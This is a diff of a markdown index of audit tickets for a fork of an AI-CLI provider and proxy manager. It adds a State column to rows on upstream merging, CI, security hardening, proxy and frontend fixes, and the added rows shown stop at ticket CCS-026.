@@ -2,112 +2,114 @@
 
 Generated 2026-12-13 from the audit described in [README.md](README.md). Machine-readable copies: [tickets.json](tickets.json), [tickets.csv](tickets.csv).
 
+Ticket status as of 2026-12-16 is in the **State** column and on each ticket's "Ticket status" line (`state` and `resolution` in tickets.json and tickets.csv); README section 10 summarizes it. The **PR #1** column and the "Status:" lines are the original audit's branch statuses.
+
 Tracks: **A** Converge: upstream sync and PR #1 landing; **B** Release engineering and CI; **C** Security hardening; **D** Proxy correctness; **E** Live config and local-data integrity; **F** Sync, backup and usage data; **G** Frontend correctness, a11y and i18n; **H** Platform, performance and developer experience.
 
 ## Index
 
-| ID | Title | Type | Pri | MS | Track | Sev | Effort | PR #1 |
-|---|---|---|---|---|---|---|---|---|
-| [CCS-001](#ccs-001--fast-forward-main-to-upstream-v3203-before-landing-any-pr-1-slice) | Fast-forward main to upstream v3.20.3 before landing any PR #1 slice | improve | P0 | M0 | A | high | S | not-applicable |
-| [CCS-002](#ccs-002--renumber-pr-1-migrations-after-upstream-v16-v18-and-detect-db-lineage-by-name-in-the-ledger) | Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger | fix | P0 | M0 | A | critical | XL | present |
-| [CCS-003](#ccs-003--keep-pr-1-snapshots-off-the-db-v6-sync-path-check-writer-schema-version-before-applying) | Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying | fix | P0 | M0 | A | high | S | present |
-| [CCS-004](#ccs-004--re-land-pr-1-as-40-stacked-slices-of-whole-first-parent-steps-cherry-pick--m-1---no-ff) | Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff) | improve | P0 | M0 | A | high | L | not-applicable |
-| [CCS-005](#ccs-005--port-upstreams-16-servicesproxyrs-commits-into-pr-1s-split-takeover-modules) | Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules | fix | P0 | M0 | A | high | XL | present |
-| [CCS-006](#ccs-006--port-upstream-proxy-fixes-routes-and-official-codex-rules-into-pr-1-pipeline-stages-via-a-port-map) | Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map | fix | P0 | M0 | A | high | XL | present |
-| [CCS-007](#ccs-007--port-codex-0149-config-only-writes-into-the-codex-adapter-drop-the-preserve-auth-default-flip) | Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip | fix | P0 | M0 | A | high | XL | present |
-| [CCS-008](#ccs-008--rebuild-the-codex-oauth-auth-stage-on-upstreams-multi-account-manager-send-the-workspace-id) | Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id | fix | P0 | M0 | A | high | M | present |
-| [CCS-009](#ccs-009--gate-each-fork-pre-release-on-an-upgradedowngrademixed-peer-sync-test-matrix) | Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix | improve | P0 | M0 | A | high | M | present |
-| [CCS-010](#ccs-010--isolate-the-keychain-credentialstore-in-settings-tests-red-ubuntu-job-and-run-a-real-secret-service-test-in-ci) | Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI | fix | P0 | M0 | B | high | M | present |
-| [CCS-011](#ccs-011--fix-the-cfg-gated-windowsmacos-clippy-errors-and-add-cross-target-clippy-to-ci) | Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI | fix | P0 | M0 | B | high | S | present |
-| [CCS-012](#ccs-012--make-supply-chain-checks-pass-zip-default-features-bzip2-106-musl-override-prod-npm-advisories) | Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories | fix | P0 | M0 | B | high | S | present |
-| [CCS-013](#ccs-013--point-fork-builds-at-a-fork-owned-updater-feed-catalog-and-signing-key) | Point fork builds at a fork-owned updater feed, catalog and signing key | fix | P0 | M0 | B | high | M | present |
-| [CCS-014](#ccs-014--stop-resolving-local-env-secrets-for-deep-link-supplied-grok-build-configs-port-upstream-5811) | Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811) | fix | P0 | M0 | C | high | S | present |
-| [CCS-015](#ccs-015--accept-container-host-aliases-hostdockerinternal-etc-from-local-peers-in-the-proxy-guard) | Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard | fix | P0 | M0 | C | high | XS | present |
-| [CCS-016](#ccs-016--build-a-duplicate-fix-ledger-and-drop-pr-1-commits-that-upstream-v318-v3203-superseded) | Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded | refactor | P1 | M0 | A | medium | M | not-applicable |
-| [CCS-017](#ccs-017--re-run-pr-1s-file-splits-miscrs-librs-providerform-apptsx-on-upstreams-current-sources) | Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources | refactor | P1 | M0 | A | high | XL | present |
-| [CCS-018](#ccs-018--fix-clean-merge-breakages-useautocompact-import-revived-dead-code-modifydelete-files) | Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files | fix | P1 | M0 | A | medium | S | present |
-| [CCS-019](#ccs-019--re-apply-upstream-converter-fixes-inside-the-ir-codecs-and-pin-one-toolresult-encoding-with-goldens) | Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens | fix | P1 | M0 | A | high | XL | present |
-| [CCS-020](#ccs-020--re-home-upstream-xai-grok-oauth-support-in-pipeline-auth-transport-and-endpoint-stages) | Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages | fix | P1 | M0 | A | high | L | present |
-| [CCS-021](#ccs-021--integrate-upstreams-pi-app-through-pr-1s-adapter-form-preset-and-ingest-registries) | Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries | fix | P1 | M0 | A | medium | L | present |
-| [CCS-022](#ccs-022--adopt-upstreams-session-importers-behind-one-usage-writer-read-pool-and-byte-cursor) | Adopt upstream's session importers behind one usage writer, read pool and byte cursor | refactor | P1 | M0 | A | medium | L | present |
-| [CCS-023](#ccs-023--harvest-trusting-cray-map-its-unique-fixes-onto-slices-record-behaviour-decisions-then-archive-it) | Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it | improve | P1 | M0 | A | medium | L | not-applicable |
-| [CCS-024](#ccs-024--ship-release-notes-and-rollback-paths-for-every-user-visible-default-pr-1-changes) | Ship release notes and rollback paths for every user-visible default PR #1 changes | improve | P1 | M0 | A | medium | S | present |
-| [CCS-025](#ccs-025--fix-the-flatpak-build-libdbusmenu-typelib-eol-gnome-48-and-allow-secret-service-access) | Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access | fix | P1 | M0 | B | medium | M | present |
-| [CCS-026](#ccs-026--establish-a-codeql-baseline-config--paths-ignore-dismiss-triaged-fps-make-it-a-required-check) | Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check | improve | P1 | M0 | B | medium | M | present |
-| [CCS-027](#ccs-027--releasenightly-workflows-trigger-r2-sync-fix-asset-names-tag-concurrency-nightly-s3-guard-smoke-visibility) | Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility | fix | P1 | M0 | B | high | L | not-applicable |
-| [CCS-028](#ccs-028--fix-mains-baseline-root-safe-export-test-poisoned-test-mutex-node-22-in-ci-missing-locale-keys) | Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys | fix | P1 | M0 | B | medium | L | partial |
-| [CCS-029](#ccs-029--keep-one-proxy-guard-when-merging-cray-pr-1-accessguard-plus-crays-token-features) | Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features | refactor | P1 | M0 | C | high | M | present |
-| [CCS-030](#ccs-030--purge-the-context7-key-from-pr-1-roadmap-docs-and-confirm-revocation) | Purge the Context7 key from PR #1 roadmap docs and confirm revocation | fix | P1 | M0 | C | low | XS | partial |
-| [CCS-031](#ccs-031--map-upstreams-pricing-commits-and-modelsdev-sync-onto-pr-1s-pricing-data-model) | Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model | fix | P2 | M0 | A | medium | M | present |
-| [CCS-032](#ccs-032--run-backend-ci-in-parallel-with-frontend-and-report-all-linttest-failures-no-fail-fast) | Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast) | improve | P2 | M0 | B | medium | M | present |
-| [CCS-033](#ccs-033--bind-vault-placeholders-to-their-owning-provider-and-reject-foreign-refs-on-import) | Bind vault placeholders to their owning provider and reject foreign refs on import | fix | P0 | M1 | C | high | M | present |
-| [CCS-034](#ccs-034--make-share-bundle-import-inert-disable-mcp-show-commandshosts-stop-key-carry-over) | Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over | fix | P0 | M1 | C | high | M | present |
-| [CCS-035](#ccs-035--close-exportshare-redaction-gaps-camelcase-keys-key-pool-usage-creds-mcp-argsurls) | Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs | fix | P1 | M1 | C | high | M | present |
-| [CCS-036](#ccs-036--refuse-plaintext-and-replayed-sync-snapshots-when-e2e-encryption-is-on-mac-the-manifest) | Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest | fix | P1 | M1 | C | high | M | present |
-| [CCS-037](#ccs-037--route-every-live-config-writer-takeover-hermes-openclaw-authjson-through-one-guarded-gate) | Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate | fix | P1 | M1 | C | high | L | present |
-| [CCS-038](#ccs-038--store-copilot-github-and-codex-oauth-refresh-tokens-via-secretbackend-prov-10) | Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10) | fix | P1 | M1 | C | medium | M | present |
-| [CCS-039](#ccs-039--keep-proxylivebackup-credentials-in-the-vault-and-purge-plaintext-from-free-pagesbackups) | Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups | fix | P1 | M1 | C | medium | M | present |
-| [CCS-040](#ccs-040--strip-upstream-urlsuserinfo-from-transport-errors-bound-and-redact-lasterror-on-apistatus) | Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status | fix | P1 | M1 | C | medium | M | present |
-| [CCS-041](#ccs-041--match-copilot-balance-and-coding-plan-vendors-by-parsed-host-not-substring) | Match Copilot, balance and coding-plan vendors by parsed host, not substring | fix | P1 | M1 | C | high | M | present |
-| [CCS-042](#ccs-042--stop-logging-mcp-auth-headers-introduce-secretstring-with-redacting-debug-and-centralize-log-redaction) | Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction | refactor | P1 | M1 | C | high | L | partial |
-| [CCS-043](#ccs-043--delete-launcher-key-filesscripts-reliably-and-use-unique-per-launch-names) | Delete launcher key files/scripts reliably and use unique per-launch names | fix | P1 | M1 | C | medium | M | partial |
-| [CCS-044](#ccs-044--deep-link-review-decode-previews-with-the-import-decoder-show-stored-specs-flag-risky-env-keys) | Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys | fix | P1 | M1 | C | high | M | partial |
-| [CCS-045](#ccs-045--add-a-weekly-upstream-drift-report-merge-tree-and-an-upstream-first-policy) | Add a weekly upstream drift report (merge-tree) and an upstream-first policy | improve | P2 | M1 | A | medium | S | not-applicable |
-| [CCS-046](#ccs-046--harden-the-vault-per-db-namespace-windows-2560-byte-limit-no-memory-backend-in-release-resolve-outside-the-db-mutex) | Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex | fix | P2 | M1 | C | medium | L | present |
-| [CCS-047](#ccs-047--make-managed-policy-admin-first-and-fail-closed-enforce-it-on-switch-backfill-and-import) | Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import | fix | P2 | M1 | C | medium | M | present |
-| [CCS-048](#ccs-048--proxy-token-lifecycle-regenerate-with-hot-swap-scrub-after-validation-opt-in-loopback-auth-per-app-route-enforcement) | Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement | improve | P2 | M1 | C | medium | L | present |
-| [CCS-049](#ccs-049--strip-cookie-x-forwarded-forx-real-ip-and-chatgpt-identity-headers-before-forwarding) | Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding | fix | P2 | M1 | C | low | S | present |
-| [CCS-050](#ccs-050--keep-project-binding-backups-that-contain-api-keys-out-of-git-and-bound-their-count) | Keep project-binding backups that contain API keys out of git and bound their count | fix | P2 | M1 | C | medium | S | not-checked |
-| [CCS-051](#ccs-051--mask-secrets-in-the-live-write-diff-preview-and-universal-provider-preview) | Mask secrets in the live-write diff preview and universal-provider preview | improve | P2 | M1 | C | medium | S | present |
-| [CCS-052](#ccs-052--preserve-cli-live-config-edits-made-during-proxy-takeover-on-restore-and-hot-switch) | Preserve CLI live-config edits made during proxy takeover on restore and hot switch | fix | P1 | M2 | D | high | L | present |
-| [CCS-053](#ccs-053--serialize-proxy-lifecycle-and-per-app-takeover-teardown-with-one-lock-startstop-profile-apply) | Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply) | fix | P1 | M2 | D | medium | L | present |
-| [CCS-054](#ccs-054--make-the-raw-anthropic-transport-honor-systemenv-proxies-and-proxy-credentials) | Make the raw Anthropic transport honor system/env proxies and proxy credentials | fix | P1 | M2 | D | high | M | present |
-| [CCS-055](#ccs-055--handle-the-final-unterminated-sse-event-in-converters-and-usage-collection-unify-sse-parsing) | Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing | fix | P1 | M2 | D | medium | L | present |
-| [CCS-056](#ccs-056--make-chat-stream-converters-tolerant-null-error-placeholders-reasoning-forms-refusallegacy-deltas) | Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas | fix | P1 | M2 | D | high | XL | present |
-| [CCS-057](#ccs-057--fix-codex-tool-history-conversion-content-arrays-orphan-outputs-malformed-arguments) | Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments | fix | P1 | M2 | D | high | L | present |
-| [CCS-058](#ccs-058--fix-gemini-shadow-replay-overwriting-turns-and-send-enum-tool-schemas-via-parametersjsonschema) | Fix Gemini shadow replay overwriting turns and send enum tool schemas via parametersJsonSchema | fix | P1 | M2 | D | high | M | present |
-| [CCS-059](#ccs-059--extend-proxy-e2e-to-codexgemini-managed-auth-timeouts-and-takeover-lifecycle-run-in-ci) | Extend proxy e2e to Codex/Gemini, managed auth, timeouts and takeover lifecycle; run in CI | improve | P1 | M2 | D | medium | XL | present |
-| [CCS-060](#ccs-060--unify-file-writes-in-one-fsutil-windows-safe-atomic-rename-fsync-symlink-preservation) | Unify file writes in one fs_util: Windows-safe atomic rename, fsync, symlink preservation | fix | P1 | M2 | E | medium | L | partial |
-| [CCS-061](#ccs-061--make-settingsjson-tolerant-of-unknown-values-and-stop-overlapping-full-object-saves-reverting-fields) | Make settings.json tolerant of unknown values and stop overlapping full-object saves reverting fields | fix | P1 | M2 | E | medium | M | not-checked |
-| [CCS-062](#ccs-062--harden-codex-journal-recovery-locked-path-only-check-current-content-cover-catalogauth) | Harden Codex journal recovery: locked path only, check current content, cover catalog/auth | fix | P1 | M2 | E | medium | S | present |
-| [CCS-063](#ccs-063--stop-common-config-extraction-leaking-keyscredentials-into-shared-and-synced-snippets) | Stop common-config extraction leaking keys/credentials into shared and synced snippets | fix | P1 | M2 | E | medium | S | present |
-| [CCS-064](#ccs-064--check-ownership-before-deleting-or-replacing-same-named-skill-directories) | Check ownership before deleting or replacing same-named skill directories | fix | P1 | M2 | E | high | M | present |
-| [CCS-065](#ccs-065--backfill-external-claudemdagentsmd-edits-before-editing-or-disabling-a-prompt) | Backfill external CLAUDE.md/AGENTS.md edits before editing or disabling a prompt | fix | P1 | M2 | E | high | S | present |
-| [CCS-066](#ccs-066--make-ccs-and-the-gui-coexist-no-crash-recovery-under-a-headless-lock-read-only-db-opens) | Make ccs and the GUI coexist: no crash recovery under a headless lock, read-only DB opens | fix | P1 | M2 | E | high | M | present |
-| [CCS-067](#ccs-067--make-sync-uploads-atomic-content-addressed-artifacts-manifest-cas-and-retry-failed-auto-uploads) | Make sync uploads atomic (content-addressed artifacts, manifest CAS) and retry failed auto-uploads | fix | P1 | M2 | F | medium | L | present |
-| [CCS-068](#ccs-068--preserve-device-local-tables-and-takeover-state-on-sql-import-and-restore) | Preserve device-local tables and takeover state on SQL import and restore | fix | P1 | M2 | F | high | M | present |
-| [CCS-069](#ccs-069--stop-usage-double-counting-pruned-history-re-imports-reused-ids-partial-lines) | Stop usage double counting: pruned-history re-imports, reused ids, partial lines | fix | P1 | M2 | F | high | M | present |
-| [CCS-070](#ccs-070--serialize-optimistic-provider-switches-route-undo-through-guards-refresh-on-backend-events) | Serialize optimistic provider switches, route Undo through guards, refresh on backend events | fix | P1 | M2 | G | medium | M | present |
-| [CCS-071](#ccs-071--move-the-remaining-synchronous-features-and-sync-commands-off-the-ui-thread-and-enforce-it-in-architecture-tests) | Move the remaining synchronous features/* and sync commands off the UI thread and enforce it in architecture tests | improve | P1 | M2 | H | medium | S | not-checked |
-| [CCS-072](#ccs-072--commit-stoprestore-and-crash-recovery-per-app-keep-takeover-intent-and-notify-on-failure) | Commit stop/restore and crash recovery per app; keep takeover intent and notify on failure | fix | P2 | M2 | D | medium | S | present |
-| [CCS-073](#ccs-073--measure-stream-first-byteidle-timeouts-on-upstream-bytes-not-converter-output) | Measure stream first-byte/idle timeouts on upstream bytes, not converter output | fix | P2 | M2 | D | medium | S | present |
-| [CCS-074](#ccs-074--map-anthropic-server-tools-and-responses-textformat-correctly-across-bridges) | Map Anthropic server tools and Responses text.format correctly across bridges | fix | P2 | M2 | D | medium | S | present |
-| [CCS-075](#ccs-075--count-mid-stream-failures-as-failures-ignore-stale-half-open-probe-outcomes) | Count mid-stream failures as failures; ignore stale half-open probe outcomes | fix | P2 | M2 | D | medium | M | present |
-| [CCS-076](#ccs-076--fix-failover-and-routing-stale-switches-hysteresis-gemini-model-rules-failover-tail-round-robin-least-latency) | Fix failover and routing: stale switches, hysteresis, Gemini model rules, failover tail, round-robin, least-latency | fix | P2 | M2 | D | medium | L | present |
-| [CCS-077](#ccs-077--oauth-control-plane-read-locks-during-polling-timeouts-single-flight-refresh-401-invalidation) | OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation | fix | P2 | M2 | D | medium | L | present |
-| [CCS-078](#ccs-078--forward-upstream-rate-limit-headers-and-render-errors-in-the-clients-protocol) | Forward upstream rate-limit headers and render errors in the client's protocol | improve | P2 | M2 | D | medium | M | present |
-| [CCS-079](#ccs-079--stop-gemini-backfill-resurrecting-mcpservers-and-preserve-settingsjson-comments) | Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments | fix | P2 | M2 | E | medium | S | present |
-| [CCS-080](#ccs-080--mcp-lifecycle-remove-from-every-app-before-deleting-the-row-respect-enabledfalse) | MCP lifecycle: remove from every app before deleting the row; respect enabled:false | fix | P2 | M2 | E | medium | M | partial |
-| [CCS-081](#ccs-081--opencode-read-only-omo-import-back-up-hand-edited-jsonc-honour-opencodeconfig-and-opencodejsonc) | OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc | fix | P2 | M2 | E | medium | L | partial |
-| [CCS-082](#ccs-082--make-providermeta-forward-compatible-and-validate-opencodeopenclaw-structure-at-save) | Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save | fix | P2 | M2 | E | medium | M | partial |
-| [CCS-083](#ccs-083--fix-s3-key-encoding-and-chinafipsdualstack-endpoints) | Fix S3 key encoding and China/FIPS/dualstack endpoints | fix | P2 | M2 | F | medium | S | present |
-| [CCS-084](#ccs-084--finish-db-20-tombstones-or-remove-them-derive-auto-sync-triggers-from-syncsyncedtables) | Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES | fix | P2 | M2 | F | low | XL | present |
-| [CCS-085](#ccs-085--make-the-claude-common-config-editor-a-draft-fix-endpointspeedtest-and-preset-reset-bugs) | Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs | fix | P2 | M2 | G | high | M | present |
-| [CCS-086](#ccs-086--add-i18n-parity-ci-keys-placeholders-plurals-and-prune-orphan-locale-keys) | Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys | improve | P2 | M2 | G | medium | M | partial |
-| [CCS-087](#ccs-087--fix-broken-provider-presets-and-add-table-driven-preset-invariant-tests) | Fix broken provider presets and add table-driven preset invariant tests | fix | P2 | M2 | G | medium | L | present |
-| [CCS-088](#ccs-088--test-optimistic-mutations-and-proxy-panels-against-a-real-queryclient--msw) | Test optimistic mutations and proxy panels against a real QueryClient + MSW | improve | P2 | M2 | G | medium | M | present |
-| [CCS-089](#ccs-089--introduce-a-structured-ipc-error-contract-and-translate-backend-errors-in-all-four-locales) | Introduce a structured IPC error contract and translate backend errors in all four locales | refactor | P1 | M3 | G | high | XL | partial |
-| [CCS-090](#ccs-090--stream-sync-artifacts-to-temp-files-instead-of-holding-up-to-2x512-mb-in-memory-svc-36) | Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36) | improve | P2 | M3 | F | medium | L | present |
-| [CCS-091](#ccs-091--accessibility-pass-focus-containment-in-panels-virtualized-list-focus-combobox-labels) | Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels | improve | P2 | M3 | G | medium | M | partial |
-| [CCS-092](#ccs-092--take-backupsexports-from-a-wal-read-snapshot-recover-from-mutex-poisoning-move-cost-math-out-of-the-db-lock) | Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock | improve | P2 | M3 | H | medium | S | not-checked |
-| [CCS-093](#ccs-093--cache-per-app-proxy-runtime-config-and-current-provider-cut-per-request-clones) | Cache per-app proxy runtime config and current provider; cut per-request clones | improve | P2 | M3 | H | medium | M | partial |
-| [CCS-094](#ccs-094--lazy-load-locales-and-first-rundeep-link-dialogs-and-enforce-a-startup-bundle-budget) | Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget | improve | P2 | M3 | H | low | S | not-checked |
-| [CCS-095](#ccs-095--make-crash-reports-actionable-symbols-size-cap-frontend-errorboundary-no-env-leakage) | Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage | improve | P2 | M3 | H | medium | L | not-checked |
-| [CCS-096](#ccs-096--windowslinux-launch-fixes-bat-quoting-appimage-autostart-env-conflict-deletes) | Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes | fix | P2 | M3 | H | medium | M | present |
-| [CCS-097](#ccs-097--ship-routing-and-key-pool-ui-with-per-key-status-make-rotation-work-for-grok-build) | Ship routing and key-pool UI with per-key status; make rotation work for Grok Build | improve | P3 | M3 | D | medium | L | present |
-| [CCS-098](#ccs-098--introduce-a-single-vendor-registry-that-generates-per-app-presets-with-stable-ids) | Introduce a single vendor registry that generates per-app presets with stable ids | refactor | P3 | M3 | G | high | XL | present |
-| [CCS-099](#ccs-099--generate-the-invoke-handler-from-tauri-specta-and-remove-unused-commands-wrappers-and-dead-code) | Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code | refactor | P3 | M3 | H | medium | L | present |
-| [CCS-100](#ccs-100--decouple-the-ccs-cli-from-tauriwebkit-as-the-first-step-of-the-crate-split) | Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split | improve | P3 | M3 | H | medium | XL | present |
+| ID | Title | Type | Pri | MS | Track | Sev | Effort | PR #1 | State |
+|---|---|---|---|---|---|---|---|---|---|
+| [CCS-001](#ccs-001--fast-forward-main-to-upstream-v3203-before-landing-any-pr-1-slice) | Fast-forward main to upstream v3.20.3 before landing any PR #1 slice | improve | P0 | M0 | A | high | S | not-applicable | done |
+| [CCS-002](#ccs-002--renumber-pr-1-migrations-after-upstream-v16-v18-and-detect-db-lineage-by-name-in-the-ledger) | Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger | fix | P0 | M0 | A | critical | XL | present | done |
+| [CCS-003](#ccs-003--keep-pr-1-snapshots-off-the-db-v6-sync-path-check-writer-schema-version-before-applying) | Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying | fix | P0 | M0 | A | high | S | present | done |
+| [CCS-004](#ccs-004--re-land-pr-1-as-40-stacked-slices-of-whole-first-parent-steps-cherry-pick--m-1---no-ff) | Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff) | improve | P0 | M0 | A | high | L | not-applicable | done |
+| [CCS-005](#ccs-005--port-upstreams-16-servicesproxyrs-commits-into-pr-1s-split-takeover-modules) | Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules | fix | P0 | M0 | A | high | XL | present | done |
+| [CCS-006](#ccs-006--port-upstream-proxy-fixes-routes-and-official-codex-rules-into-pr-1-pipeline-stages-via-a-port-map) | Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map | fix | P0 | M0 | A | high | XL | present | partial |
+| [CCS-007](#ccs-007--port-codex-0149-config-only-writes-into-the-codex-adapter-drop-the-preserve-auth-default-flip) | Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip | fix | P0 | M0 | A | high | XL | present | done |
+| [CCS-008](#ccs-008--rebuild-the-codex-oauth-auth-stage-on-upstreams-multi-account-manager-send-the-workspace-id) | Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id | fix | P0 | M0 | A | high | M | present | done |
+| [CCS-009](#ccs-009--gate-each-fork-pre-release-on-an-upgradedowngrademixed-peer-sync-test-matrix) | Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix | improve | P0 | M0 | A | high | M | present | partial |
+| [CCS-010](#ccs-010--isolate-the-keychain-credentialstore-in-settings-tests-red-ubuntu-job-and-run-a-real-secret-service-test-in-ci) | Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI | fix | P0 | M0 | B | high | M | present | done |
+| [CCS-011](#ccs-011--fix-the-cfg-gated-windowsmacos-clippy-errors-and-add-cross-target-clippy-to-ci) | Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI | fix | P0 | M0 | B | high | S | present | done |
+| [CCS-012](#ccs-012--make-supply-chain-checks-pass-zip-default-features-bzip2-106-musl-override-prod-npm-advisories) | Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories | fix | P0 | M0 | B | high | S | present | done |
+| [CCS-013](#ccs-013--point-fork-builds-at-a-fork-owned-updater-feed-catalog-and-signing-key) | Point fork builds at a fork-owned updater feed, catalog and signing key | fix | P0 | M0 | B | high | M | present | done |
+| [CCS-014](#ccs-014--stop-resolving-local-env-secrets-for-deep-link-supplied-grok-build-configs-port-upstream-5811) | Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811) | fix | P0 | M0 | C | high | S | present | done |
+| [CCS-015](#ccs-015--accept-container-host-aliases-hostdockerinternal-etc-from-local-peers-in-the-proxy-guard) | Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard | fix | P0 | M0 | C | high | XS | present | done |
+| [CCS-016](#ccs-016--build-a-duplicate-fix-ledger-and-drop-pr-1-commits-that-upstream-v318-v3203-superseded) | Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded | refactor | P1 | M0 | A | medium | M | not-applicable | done |
+| [CCS-017](#ccs-017--re-run-pr-1s-file-splits-miscrs-librs-providerform-apptsx-on-upstreams-current-sources) | Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources | refactor | P1 | M0 | A | high | XL | present | done |
+| [CCS-018](#ccs-018--fix-clean-merge-breakages-useautocompact-import-revived-dead-code-modifydelete-files) | Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files | fix | P1 | M0 | A | medium | S | present | done |
+| [CCS-019](#ccs-019--re-apply-upstream-converter-fixes-inside-the-ir-codecs-and-pin-one-toolresult-encoding-with-goldens) | Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens | fix | P1 | M0 | A | high | XL | present | partial |
+| [CCS-020](#ccs-020--re-home-upstream-xai-grok-oauth-support-in-pipeline-auth-transport-and-endpoint-stages) | Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages | fix | P1 | M0 | A | high | L | present | done |
+| [CCS-021](#ccs-021--integrate-upstreams-pi-app-through-pr-1s-adapter-form-preset-and-ingest-registries) | Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries | fix | P1 | M0 | A | medium | L | present | done |
+| [CCS-022](#ccs-022--adopt-upstreams-session-importers-behind-one-usage-writer-read-pool-and-byte-cursor) | Adopt upstream's session importers behind one usage writer, read pool and byte cursor | refactor | P1 | M0 | A | medium | L | present | done |
+| [CCS-023](#ccs-023--harvest-trusting-cray-map-its-unique-fixes-onto-slices-record-behaviour-decisions-then-archive-it) | Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it | improve | P1 | M0 | A | medium | L | not-applicable | partial |
+| [CCS-024](#ccs-024--ship-release-notes-and-rollback-paths-for-every-user-visible-default-pr-1-changes) | Ship release notes and rollback paths for every user-visible default PR #1 changes | improve | P1 | M0 | A | medium | S | present | done |
+| [CCS-025](#ccs-025--fix-the-flatpak-build-libdbusmenu-typelib-eol-gnome-48-and-allow-secret-service-access) | Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access | fix | P1 | M0 | B | medium | M | present | partial |
+| [CCS-026](#ccs-026--establish-a-codeql-baseline-config--paths-ignore-dismiss-triaged-fps-make-it-a-required-check) | Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check | improve | P1 | M0 | B | medium | M | present | partial |
